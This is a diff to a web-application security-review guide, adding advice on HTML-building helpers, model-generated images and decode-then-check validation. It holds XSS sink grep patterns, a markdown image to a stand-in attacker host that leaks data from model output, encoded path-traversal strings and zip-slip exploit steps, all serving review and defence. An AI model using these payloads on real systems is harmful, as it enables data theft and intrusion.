@@ -4,7 +4,7 @@
 
 ## Grep first (run from the repo root; confirm each hit in the section named)
 ```bash
-rg -n '\.innerHTML *=|\.outerHTML *=|insertAdjacentHTML|document\.write|dangerouslySetInnerHTML|v-html|bypassSecurityTrust|\{@html|\|safe\b|mark_safe|html_safe|Html\.Raw|th:utext|template\.HTML\(|render_template_string\(|\{!! ' .   # §1
+rg -n '\.innerHTML *=|\.outerHTML *=|insertAdjacentHTML|document\.write|dangerouslySetInnerHTML|v-html|bypassSecurityTrust|\{@html|\|safe\b|mark_safe|html_safe|Html\.Raw|th:utext|template\.HTML\(|render_template_string\(|\{!! ' .   # §1. For each hit, open the function that BUILDS the HTML: is escaping its first step? Text from a model: are image addresses checked as well as links?
 rg -n 'DOMPurify\.sanitize\(.*(ADD_TAGS|ADD_ATTR|ALLOW_UNKNOWN_PROTOCOLS|ALLOWED_URI_REGEXP)' .                 # §1 widened sanitizer
 rg -n 'csrf_exempt|csrf\(\)\.disable|csrf: *false|verify_authenticity_token|IgnoreAntiforgeryToken' .        # §3
 rg -n -i -e 'text/plain|x-www-form-urlencoded|type:\s*["\x27]\*/\*|get_json\(\s*force|x-http-method(-override)?|methodOverride|["\x27]_method["\x27]' -g '!*.md' -g '!*lock*' .   # §3 JSON APIs that also parse form or text bodies, or let a header or field change the method: reachable by a cross-site form
@@ -25,7 +25,7 @@ rg -n -U -i -e 'catch[^{\n]*\{[^}]{0,200}(allow\w*|ok|valid|authori[sz]ed|safe|p
 rg -n -i '\b(console|logger|log)\.(log|info|debug|warn|error)\(.*(password|secret|token|authorization)' .   # §16
 ```
 
-Labels: A05:2025 Injection incl. XSS (A03:2021); A02:2025 Misconfiguration (A05:2021); A01:2025 for CORS, open redirect and path traversal; A04:2025 Crypto (A02:2021); A06 Insecure Design (races); A08 Integrity (SRI); A09 Logging and Alerting; **A10:2025 Mishandling of Exceptional Conditions** (new). CWE-79, 352 (#3 in 2025), 22, 601, 434, 444, 942, 1021, 362/367, 327/329/330/338, 209, 117, 532, 636, 703/754/755. ASVS `v5.0.0-` V1, V3, V5, V11, V12, V16.
+Labels: A05:2025 Injection incl. XSS (A03:2021); A02:2025 Misconfiguration (A05:2021); A01:2025 for CORS, open redirect and path traversal; A04:2025 Crypto (A02:2021); A06 Insecure Design (races); A08 Integrity (SRI); A09 Logging and Alerting; **A10:2025 Mishandling of Exceptional Conditions** (new). CWE-79, 352 (#3 in 2025), 22, 601, 434, 444, 942, 1021, 362/367, 327/329/330/338, 209, 117, 532, 636, 703/754/755. ASVS `v5.0.0`: V1, V3, V5, V11, V12, V16.
 
 Frameworks escape by default, so **most real XSS goes through a named opt-out API**. Grep the escape hatches, then check whether user data reaches them unsanitized.
 
@@ -57,6 +57,8 @@ const safe = (u => { try { return ['http:','https:'].includes(new URL(u).protoco
 <a href={safe} rel="noopener noreferrer">site</a>
 ```
 Markdown renderers: disable raw HTML (`html: false` in markdown-it; `sanitize` or rehype-sanitize), and check the link and image schemes they allow.
+
+**Helpers that build HTML.** The sink is often harmless to look at: `dangerouslySetInnerHTML={{ __html: formatNote(text) }}`. Open `formatNote` and look for escaping as its **first** step, before it adds its own tags (line breaks, links, highlights). Escaping afterwards, or only in one branch, is stored XSS. If the text comes from a language model, also check whether the result can contain an image: the browser loads an image address without a click, so `![x](https://evil.example/?d=<data>)` sends data out. Allow images only from a fixed list of hosts, and treat links the same way (llm-and-ai-apps.md §2).
 
 **DOMPurify pitfalls (each is a finding when user data flows through).**
 - Config widens the allowlist: `ADD_TAGS: ['script'|'iframe']`, `ADD_ATTR: ['onclick'...]`, `ALLOWED_URI_REGEXP` that admits `javascript:`, `ALLOW_UNKNOWN_PROTOCOLS: true`, `WHOLE_DOCUMENT`/`FORCE_BODY` changes without review, hooks (`addHook`) that re-add attributes.
@@ -198,6 +200,8 @@ def safe_next(nxt: str | None) -> str:
 **Upload exploits.** A web shell (`.php`, `.jsp`, `.aspx`) lands in the webroot. SVG/HTML uploads served inline become stored XSS. Polyglots. Content-Type spoofing. Zip-slip on extraction (`../../app/config`). Zip bombs. ImageMagick/Ghostscript/ExifTool parser exploits. Overwrites via user-chosen names. XXE in DOCX/XLSX/SVG.
 
 **Fix.** Allowlist extensions and check magic bytes. Generate random storage names. Store outside the webroot or in object storage. Cap size and count. Serve from a separate sandbox domain with `Content-Disposition: attachment`, `X-Content-Type-Options: nosniff` and a restrictive CSP. Re-encode images. Scan if required. Sandbox the parsers. When extracting archives, validate each entry's resolved path and cap the total uncompressed size and entry count.
+
+**Decode first, then check, then use exactly that value.** A check on the raw text is worthless when a later step decodes it: `..%2f`, `%252e%252e/`, full-width dots or a double slash pass the filter and become `../` afterwards. For paths: decode once, build the absolute path, check it against the allowed folder, open that same path. For URLs: parse once, check scheme and host of the parsed result, and request that same object, not the original string. Refuse input that still contains an encoded separator after decoding.
 
 **Zip slip exploit.** 1) Build an archive whose entry is named `../../../app/views/index.ejs` (or an absolute path, or a symlink entry pointing at `/etc` followed by a file written "inside" it). 2) Upload it to any import/theme/plugin/backup feature. 3) The extractor writes outside the target directory: overwritten templates or code give RCE, overwritten `authorized_keys`/cron give a shell. `tarfile.extractall()` without a filter, `ZipFile.extractall` in old Pythons, Java `ZipInputStream` + `new File(dest, entry.getName())`, Go `filepath.Join(dest, f.Name)`, Node `adm-zip`/`unzipper` with unchecked names.
 ```python
@@ -365,7 +369,7 @@ rg -n 'console\.log\(req\.(body|headers)|logger\.\w+\(.*request\.(headers|body|d
 - [ ] Email templates auto-escape; HTML-to-PDF renderers run without JS/`file://`/internal network access
 - [ ] No deep merge of request data; `__proto__`/`constructor`/`prototype` keys blocked; scalar params type-checked (no array/object smuggling); outbound query strings built with an encoder
 - [ ] CSV/XLSX exports neutralize cells starting with `=`, `+`, `-`, `@`, tab, CR
-- [ ] File paths canonicalized and prefix-checked, or replaced by ID mapping
+- [ ] File paths and URLs decoded first, then checked, and the checked value is the one used; paths canonicalized and prefix-checked, or replaced by ID mapping
 - [ ] Proxy chain uses HTTP/2 end-to-end or rejects ambiguous CL/TE; dynamic responses `no-store, private`; unkeyed headers not reflected
 - [ ] Cookie-authenticated JSON APIs refuse non-JSON content types and method overrides; back ends fail closed when a gateway header is missing; authenticated API responses are `no-store`/`private` and never keyed without the user
 - [ ] Host header allowlisted; absolute URLs built from config
